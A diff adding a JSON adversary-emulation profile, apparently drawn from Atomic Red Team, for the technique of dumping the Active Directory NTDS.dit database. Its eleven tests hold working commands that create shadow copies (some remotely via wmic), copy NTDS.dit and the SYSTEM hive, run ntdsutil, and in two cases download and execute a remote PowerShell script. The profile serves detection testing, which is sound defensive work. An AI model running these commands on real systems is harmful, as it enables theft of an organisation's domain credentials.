@@ -1,0 +1,113 @@
+{
+  "profile_id": "profile_t1003_003",
+  "name": "T1003.003: OS Credential Dumping: NTDS",
+  "tactical_phase": "Credential Access",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1003.003.",
+  "technique_ids": [
+    "T1003.003"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9,
+    10,
+    11
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Create Volume Shadow Copy with vssadmin",
+      "auto_generated_guid": "dcebead7-6c28-4b4b-bf3c-79deb1b1fc7f",
+      "executor": "command_prompt",
+      "command": "vssadmin.exe create shadow /for=#{drive_letter}\n"
+    },
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Copy NTDS.dit from Volume Shadow Copy",
+      "auto_generated_guid": "c6237146-9ea6-4711-85c9-c56d263a6b03",
+      "executor": "command_prompt",
+      "command": "copy #{vsc_name}\\Windows\\NTDS\\NTDS.dit #{extract_path}\\ntds.dit\ncopy #{vsc_name}\\Windows\\System32\\config\\SYSTEM #{extract_path}\\VSC_SYSTEM_HIVE\nreg save HKLM\\SYSTEM #{extract_path}\\SYSTEM_HIVE\n"
+    },
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Dump Active Directory Database with NTDSUtil",
+      "auto_generated_guid": "2364e33d-ceab-4641-8468-bfb1d7cc2723",
+      "executor": "command_prompt",
+      "command": "mkdir #{output_folder}\nntdsutil \"ac i ntds\" \"ifm\" \"create full #{output_folder}\" q q\n"
+    },
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Create Volume Shadow Copy with WMI",
+      "auto_generated_guid": "224f7de0-8f0a-4a94-b5d8-989b036c86da",
+      "executor": "command_prompt",
+      "command": "wmic shadowcopy call create Volume=#{drive_letter}\n"
+    },
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Create Volume Shadow Copy remotely with WMI",
+      "auto_generated_guid": "d893459f-71f0-484d-9808-ec83b2b64226",
+      "executor": "command_prompt",
+      "command": "wmic /node:\"#{target_host}\" shadowcopy call create Volume=#{drive_letter}\n"
+    },
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Create Volume Shadow Copy remotely (WMI) with esentutl",
+      "auto_generated_guid": "21c7bf80-3e8b-40fa-8f9d-f5b194ff2865",
+      "executor": "command_prompt",
+      "command": "wmic /node:\"#{target_host}\" process call create \"cmd.exe /c esentutl.exe /y /vss #{source_path} /d #{target_path}\"\n"
+    },
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Create Volume Shadow Copy with Powershell",
+      "auto_generated_guid": "542bb97e-da53-436b-8e43-e0a7d31a6c24",
+      "executor": "powershell",
+      "command": "$r = (gwmi -list win32_shadowcopy).Create('#{drive_letter}','ClientAccessible')\n$Shadow_Id =  $r.ShadowId\nSet-Content -Path \"$env:TEMP/shadow_id.txt\" -Value \"$Shadow_Id\"\n"
+    },
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Create Symlink to Volume Shadow Copy",
+      "auto_generated_guid": "21748c28-2793-4284-9e07-d6d028b66702",
+      "executor": "command_prompt",
+      "command": "vssadmin.exe create shadow /for=#{drive_letter}\nmklink /D #{symlink_path} \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\n"
+    },
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Create Volume Shadow Copy with diskshadow",
+      "auto_generated_guid": "b385996c-0e7d-4e27-95a4-aca046b119a7",
+      "executor": "command_prompt",
+      "command": "mkdir c:\\exfil\ndiskshadow.exe /s #{filename}\n"
+    },
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Copy NTDS in low level NTFS acquisition via MFT parsing",
+      "auto_generated_guid": "f57cb283-c131-4e2f-8a6c-363d575748b2",
+      "executor": "powershell",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR #{script_url} -UseBasicParsing)\nUnderlay-Copy -Mode MFT -SourceFile C:\\Windows\\NTDS\\ntds.dit -DestinationFile #{extract_path}\\ntds.dit\nUnderlay-Copy -Mode MFT -SourceFile C:\\Windows\\System32\\config\\SYSTEM -DestinationFile #{extract_path}\\SYSTEM_HIVE\n"
+    },
+    {
+      "technique_id": "T1003.003",
+      "technique_name": "OS Credential Dumping: NTDS",
+      "name": "Copy NTDS in low level NTFS acquisition via fsutil",
+      "auto_generated_guid": "c7be89f7-5d06-4321-9f90-8676a77e0502",
+      "executor": "powershell",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR #{script_url} -UseBasicParsing)\nUnderlay-Copy -Mode Metadata -SourceFile C:\\Windows\\NTDS\\ntds.dit -DestinationFile #{extract_path}\\ntds.dit\nUnderlay-Copy -Mode Metadata -SourceFile C:\\Windows\\System32\\config\\SYSTEM -DestinationFile #{extract_path}\\SYSTEM_HIVE\n"
+    }
+  ]
+}
